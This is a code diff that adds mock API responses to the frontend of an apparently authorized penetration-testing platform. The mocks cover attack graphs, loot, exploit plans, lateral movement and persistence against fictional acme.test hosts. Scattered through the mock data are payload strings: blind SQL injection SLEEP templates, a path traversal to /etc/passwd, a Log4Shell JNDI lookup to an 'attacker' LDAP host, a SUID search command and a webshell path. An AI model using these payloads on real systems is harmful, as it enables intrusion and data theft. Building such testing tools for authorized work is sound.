@@ -3184,6 +3184,432 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return MOCK_KNOWLEDGE_DOCS.find((doc) => doc.id === Number(seg[1])) ?? {};
   }
 
+  // ── 攻击路线图扩建 mock（A1-E2）──
+  if (seg[0] === "tasks" && seg[2] === "attack-graph" && m === "GET") {
+    return {
+      nodes: [
+        {
+          id: "10",
+          kind: "goal",
+          state: "done",
+          title: "目标：app.acme.test",
+          in_degree: 0,
+          confluence: false,
+          is_finding: false,
+          ts: "2026-11-15T10:00:00Z",
+        },
+        {
+          id: "21",
+          kind: "fact",
+          state: "done",
+          title: "发现登录接口 /api/login",
+          in_degree: 1,
+          confluence: false,
+          is_finding: false,
+          ts: "2026-11-15T10:05:00Z",
+        },
+        {
+          id: "22",
+          kind: "fact",
+          state: "done",
+          title: "参数 redirect 可控",
+          in_degree: 1,
+          confluence: false,
+          is_finding: false,
+          ts: "2026-11-15T10:06:00Z",
+        },
+        {
+          id: "30",
+          kind: "finding",
+          state: "confirmed",
+          title: "SSRF via redirect",
+          severity: "high",
+          in_degree: 2,
+          confluence: true,
+          is_finding: true,
+          ts: "2026-11-15T10:12:00Z",
+        },
+      ],
+      edges: [
+        { from: "10", to: "21", rel: "spawns" },
+        { from: "10", to: "22", rel: "spawns" },
+        { from: "21", to: "30", rel: "yields" },
+        { from: "22", to: "30", rel: "yields" },
+      ],
+      confluences: 1,
+      node_count: 4,
+      edge_count: 4,
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "loot" && m === "GET") {
+    return {
+      items: [
+        {
+          id: 1,
+          task_id: seg[1],
+          kind: "credential",
+          label: "admin@app / 管理员会话",
+          value_preview: "eyJh…****(182)",
+          scope_asset: "app.acme.test",
+          source_finding: "弱口令",
+          note: "",
+          created_at: "2026-11-15T10:20:00Z",
+        },
+        {
+          id: 2,
+          task_id: seg[1],
+          kind: "token",
+          label: "内部 API Bearer",
+          value_preview: "sk-l…****(48)",
+          scope_asset: "api.acme.test",
+          note: "",
+          created_at: "2026-11-15T10:25:00Z",
+        },
+      ],
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "board" && m === "GET") {
+    return {
+      entries: [
+        {
+          id: 1,
+          task_id: seg[1],
+          lane: "web-recon",
+          key: "subdomains",
+          value: "发现 7 个子域",
+          created_at: "2026-11-15T10:10:00Z",
+        },
+        {
+          id: 2,
+          task_id: seg[1],
+          lane: "auth-break",
+          key: "login",
+          value: "/api/login 存在限速绕过",
+          created_at: "2026-11-15T10:14:00Z",
+        },
+      ],
+      claims: [
+        {
+          id: 1,
+          task_id: seg[1],
+          asset_key: "app.acme.test",
+          claimed_by: "web-recon",
+          status: "claimed",
+          note: "",
+          created_at: "2026-11-15T10:09:00Z",
+          updated_at: "2026-11-15T10:09:00Z",
+        },
+        {
+          id: 2,
+          task_id: seg[1],
+          asset_key: "api.acme.test",
+          claimed_by: "auth-break",
+          status: "done",
+          note: "",
+          created_at: "2026-11-15T10:11:00Z",
+          updated_at: "2026-11-15T10:30:00Z",
+        },
+      ],
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "hypotheses" && m === "GET") {
+    return {
+      items: [
+        {
+          id: 1,
+          task_id: seg[1],
+          statement: "该 SSRF 可访问云元数据服务换取临时云凭据",
+          rationale: "SSRF 落点若能到 169.254.169.254（源自漏洞：SSRF via redirect）",
+          status: "validating",
+          value_score: 5,
+          cost_score: 2,
+          priority: 2.5,
+          source: "generated",
+          created_at: "2026-11-15T10:15:00Z",
+          updated_at: "2026-11-15T10:16:00Z",
+        },
+        {
+          id: 2,
+          task_id: seg[1],
+          statement: "该越权可横向枚举其它用户对象",
+          rationale: "对象级越权常可遍历可预测 id",
+          status: "open",
+          value_score: 4,
+          cost_score: 2,
+          priority: 2.0,
+          source: "generated",
+          created_at: "2026-11-15T10:17:00Z",
+          updated_at: "2026-11-15T10:17:00Z",
+        },
+      ],
+    };
+  }
+  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "poc-verify" && m === "GET") {
+    return {
+      finding_id: Number(seg[2]) || 1,
+      verdict: "partial",
+      from_capture: true,
+      passed: 3,
+      total: 4,
+      checks: [
+        { name: "基于真实抓包", pass: true, hint: "" },
+        { name: "请求方法完整", pass: true, hint: "" },
+        { name: "目标 URL 完整", pass: true, hint: "" },
+        { name: "含可复现的注入特征", pass: false, hint: "请求中未见明显 payload 特征，可能需手工补全触发点" },
+      ],
+      note: "离线就绪度核验；真实发包验证由引擎在授权范围内驱动。",
+    };
+  }
+  if (path === "/blind/plan" && m === "POST") {
+    return {
+      type: "time",
+      charset_range: { lo: 32, hi: 126 },
+      bits_per_char: 8,
+      max_len: 64,
+      est_requests: 520,
+      oracle_true: "响应延迟 > 阈值（如 SLEEP(3) 条件命中）",
+      oracle_false: "响应未延迟",
+      steps: [
+        {
+          phase: "length",
+          index: 0,
+          technique: "二分长度：IF(LENGTH((SELECT target_value)) > N, SLEEP(3), 0)",
+          oracle: "命中则真，约 log2(maxLen) 次",
+        },
+        {
+          phase: "char",
+          index: 1,
+          technique: "IF(ASCII(SUBSTRING((SELECT target_value),1,1)) > M, SLEEP(3), 0)",
+          oracle: "对 M 做 [32,126] 二分，约 8 次定一个字符",
+        },
+      ],
+      note: "离线规划；真实发包与自适应阈值由引擎驱动。仅限授权目标。",
+    };
+  }
+  if (path === "/fuzz/cluster" && m === "POST") {
+    return {
+      total: 20,
+      note: "偏离主流的小簇/慢簇多对应被触发的不同代码路径，优先人工复核。",
+      clusters: [
+        {
+          status: 500,
+          len_bucket: 1024,
+          count: 1,
+          sample_payloads: ["' OR SLEEP(5)-- -"],
+          avg_millis: 5200,
+          anomaly: true,
+          share: 0.05,
+        },
+        {
+          status: 403,
+          len_bucket: 128,
+          count: 2,
+          sample_payloads: ["../../etc/passwd"],
+          avg_millis: 90,
+          anomaly: true,
+          share: 0.1,
+        },
+        {
+          status: 200,
+          len_bucket: 32,
+          count: 17,
+          sample_payloads: ["test"],
+          avg_millis: 80,
+          anomaly: false,
+          share: 0.85,
+        },
+      ],
+    };
+  }
+  if (path === "/recon/plan" && m === "POST") {
+    return {
+      domain: "acme.test",
+      note: "先被动后主动，被动阶段零接触。",
+      steps: [
+        {
+          phase: "passive",
+          name: "证书透明枚举",
+          goal: "收集子域",
+          technique: "crt.sh / censys",
+          kb_query: "子域枚举",
+        },
+        {
+          phase: "active",
+          name: "爬取与 JS 端点抽取",
+          goal: "挖隐藏 API",
+          technique: "katana / linkfinder",
+          kb_query: "端点发现",
+        },
+      ],
+    };
+  }
+  if (path === "/cve/match" && m === "POST") {
+    return {
+      product: "log4j",
+      version: "2.14.1",
+      count: 1,
+      note: "保守关键词匹配，需人工确认版本区间。",
+      matches: [
+        {
+          cve: "CVE-2021-44228",
+          product: "log4j",
+          affected: "2.0-beta9 ~ 2.14.1",
+          title: "Log4Shell JNDI 远程代码执行",
+          severity: "critical",
+          exploit: "注入 ${jndi:ldap://attacker/a}",
+          kb_query: "不安全反序列化",
+        },
+      ],
+    };
+  }
+  if (path === "/exploit/exec-plan" && m === "POST") {
+    return {
+      ready_count: 1,
+      total: 2,
+      note: "串行门控：每步需前置满足 + 高风险步人工确认。",
+      steps: [
+        {
+          order: 1,
+          stage: "立足点",
+          action: "确认注入点",
+          technique: "布尔盲注探测",
+          precondition: "",
+          outcome: "确认可注入",
+          risk: "low",
+          gate: "ready",
+          require_confirm: false,
+          note: "前置满足且已确认，可执行",
+        },
+        {
+          order: 2,
+          stage: "影响",
+          action: "导出数据库",
+          technique: "UNION 提取",
+          precondition: "注入点已确认",
+          outcome: "取得数据",
+          risk: "high",
+          gate: "await_confirm",
+          require_confirm: true,
+          note: "高风险步骤，需人工确认后才能执行",
+        },
+      ],
+    };
+  }
+  if (path === "/privesc/plan" && m === "POST") {
+    return {
+      os: "linux",
+      note: "仅供授权测试；执行前记录基线。",
+      items: [
+        { category: "SUID", check: "find / -perm -4000 -type f 2>/dev/null", vector: "SUID 二进制匹配 GTFOBins 提权" },
+        { category: "sudo", check: "sudo -l", vector: "可免密/可被滥用的 sudo 命令" },
+      ],
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "lateral" && m === "GET") {
+    return {
+      cred_count: 2,
+      host_count: 3,
+      pivot_findings: ["SSRF via redirect"],
+      note: "离线规划；横移仅限授权网段。",
+      steps: [
+        {
+          phase: "凭据复用",
+          action: "用已捕获凭据对邻接服务做喷洒/重放",
+          basis: "2 份可复用凭据",
+          technique: "password spraying / cookie 重放",
+        },
+        {
+          phase: "支点建立",
+          action: "经漏洞建立内网通道",
+          basis: "可用支点：SSRF via redirect",
+          technique: "SSRF 打隧道或 gopher 打内网服务",
+        },
+      ],
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "authz-surface" && m === "GET") {
+    return {
+      count: 1,
+      note: "从证据中抽取带对象 id 的端点；逐个做越权测试。",
+      endpoints: [
+        {
+          url: "https://app.acme.test/api/orders/1024",
+          id_tokens: ["1024"],
+          source_finding: "IDOR 订单越权",
+          tests: [
+            "BOLA 横向：换他人 id 看是否返回他人数据",
+            "BFLA 纵向：低权账号访问高权功能端点",
+            "id 遍历：小范围遍历检测批量越权",
+          ],
+        },
+      ],
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "attack-mitre" && m === "GET") {
+    return {
+      mapped: 1,
+      tactics: [
+        { tactic: "Credential Access", count: 1 },
+        { tactic: "Discovery", count: 1 },
+      ],
+      items: [
+        {
+          finding_id: "30",
+          name: "SSRF via redirect",
+          vulnclass: "SSRF",
+          severity: "high",
+          tags: [
+            { tactic: "Discovery", technique_id: "T1046", technique: "Network Service Discovery" },
+            { tactic: "Credential Access", technique_id: "T1552.005", technique: "Cloud Instance Metadata API" },
+          ],
+        },
+      ],
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "target-scope" && seg[3] === "check" && m === "GET") {
+    return { target: "app.acme.test", in_scope: true, reason: "在范围内" };
+  }
+  if (seg[0] === "tasks" && seg[2] === "target-scope" && m === "GET") {
+    return {
+      rules: [
+        {
+          id: 1,
+          task_id: seg[1],
+          kind: "allow",
+          pattern: ".acme.test",
+          note: "授权域",
+          created_at: "2026-11-15T09:00:00Z",
+        },
+        {
+          id: 2,
+          task_id: seg[1],
+          kind: "deny",
+          pattern: "admin.acme.test",
+          note: "排除生产后台",
+          created_at: "2026-11-15T09:01:00Z",
+        },
+      ],
+    };
+  }
+  if (seg[0] === "tasks" && seg[2] === "persistence" && m === "GET") {
+    return {
+      active: 1,
+      marks: [
+        {
+          id: 1,
+          task_id: seg[1],
+          host: "app.acme.test",
+          kind: "webshell",
+          location: "/uploads/x.php",
+          cleanup: "rm /uploads/x.php",
+          status: "active",
+          created_at: "2026-11-15T10:40:00Z",
+          updated_at: "2026-11-15T10:40:00Z",
+        },
+      ],
+    };
+  }
+
   // ── 通知推送：meta 是对象（含 kinds 数组），读兜底的 {} 会让 kinds.find 崩。──
   if (path === "/notify/meta" && m === "GET") {
     return {
